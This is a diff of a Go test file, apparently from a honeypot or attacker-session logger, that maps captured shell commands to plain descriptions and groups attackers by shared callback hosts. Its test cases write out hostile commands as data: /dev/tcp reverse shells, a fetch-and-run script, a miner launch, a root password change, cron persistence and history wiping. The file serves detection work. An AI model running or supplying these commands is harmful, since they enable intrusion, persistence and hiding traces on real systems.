@@ -383,6 +383,11 @@ func TestWhatACommandIsFor(t *testing.T) {
 		{"echo $(pgrep xmrig) || nohup /tmp/.x/xmrig -c /tmp/.x/c.json &", "looked at what is running, started a program in the background, set a miner up"},
 		{"echo 'root:x'|chpasswd", "changed passwords"},
 		{"bash -i >& /dev/tcp/192.0.2.1/4444 0>&1", "opened a shell to a server of theirs"},
+		{"0<&196;exec 196<>/dev/tcp/192.0.2.1/4444; sh <&196 >&196 2>&196", "opened a shell to a server of theirs"},
+		{"exec 5<>/dev/tcp/192.0.2.1/4444;cat <&5 | while read line; do $line 2>&5 >&5; done", "opened a shell to a server of theirs"},
+		{"sh 5<> /dev/tcp/192.0.2.1/4444 0<&5", "opened a shell to a server of theirs 192.0.2.1"},
+		{"exec 3<>/dev/tcp/192.0.2.1/80; printf 'GET /a.sh HTTP/1.0\\r\\n\\r\\n' >&3; cat <&3 > /tmp/a.sh; sh /tmp/a.sh", ""}, // a download, which has an event of its own
+		{"timeout 3 bash -c 'echo > /dev/tcp/192.0.2.1/22' && echo open", ""},
 		{"(crontab -l; echo '* * * * * /tmp/x') | crontab -", "put jobs in cron"},
 		{"crontab -r", "emptied cron"},
 		{"unset HISTFILE; history -c", "removed their traces"},
@@ -441,6 +446,18 @@ func TestTaken(t *testing.T) {
 		if got := p.Taken[i].String(); got != want {
 			t.Errorf("%q, want %q", got, want)
 		}
+	}
+}
+
+// Two whose commands say to the same place that they ran are one party as well.
+func TestWhereTheyCheckIn(t *testing.T) {
+	in := event.Event{Kind: event.CheckIn, Host: "probe7.abc123.oast.fun", Data: map[string]any{"place": "oast abc123", "how": "dns"}}
+	j := NewJournal()
+	tale(j, "192.0.2.1", "a", began, login("root", "x", true), in)
+	tale(j, "192.0.2.2", "b", began, login("root", "x", true), in)
+	st := j.Tell(began, 10)
+	if len(st.Parties) != 1 || len(st.Parties[0].Calls) == 0 || st.Parties[0].Calls[0] != (Mark{Drop, "oast abc123"}) {
+		t.Fatalf("%+v", st.Parties)
 	}
 }
 
